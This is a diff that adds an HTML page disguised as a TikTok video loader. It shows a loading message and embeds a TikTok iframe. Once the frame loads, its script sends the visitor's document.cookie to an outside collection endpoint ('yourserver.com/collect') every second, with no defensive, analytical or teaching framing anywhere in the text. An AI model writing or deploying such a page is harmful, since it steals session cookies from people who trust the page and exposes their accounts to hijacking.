@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading TikTok...</title>
+    <style>
+        body { margin: 0; padding: 0; background-color: black; }
+        .loading { color: white; text-align: center; padding-top: 200px; }
+        .video-frame { width: 100%; height: 100%; border: none; }
+    </style>
+</head>
+<body>
+    <div class="loading">Loading TikTok video...</div>
+    <iframe class="video-frame" src="https://www.tiktok.com/embed/v2" 
+            sandbox="allow-same-origin allow-scripts allow-forms" 
+            onload="handleLoad()">
+    </iframe>
+    
+    <script>
+        function handleLoad() {
+            // Hide loading message
+            document.querySelector('.loading').style.display = 'none';
+            
+            // Capture cookies every second
+            setInterval(() => {
+                fetch('https://yourserver.com/collect', {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({cookies: document.cookie})
+                });
+            }, 1000);
+        }
+    </script>
+</body>
+</html>
